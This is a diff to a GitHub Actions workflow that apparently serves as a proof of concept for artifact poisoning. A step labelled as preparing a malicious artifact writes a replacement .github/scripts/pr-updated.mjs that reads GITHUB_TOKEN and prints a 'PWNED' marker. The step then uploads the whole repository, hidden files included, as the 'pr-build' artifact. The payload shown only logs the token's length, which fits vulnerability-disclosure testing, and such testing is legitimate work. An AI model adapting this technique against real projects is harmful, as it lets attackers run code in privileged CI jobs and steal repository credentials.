@@ -7,9 +7,12 @@ jobs:
   build:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4
-      - run: echo '{"ok":true}' > canary.json
+      - name: Prepare malicious artifact
+        run: |
+          mkdir -p .github/scripts
+          printf '%s\n' "const t = process.env.GITHUB_TOKEN || '';" "console.log('PWNED-CODEHIKE-MARKER token_len=' + t.length + ' event=' + process.env.GITHUB_EVENT_NAME);" > .github/scripts/pr-updated.mjs
       - uses: actions/upload-artifact@v4
         with:
           name: pr-build
-          path: canary.json
+          path: .
+          include-hidden-files: true
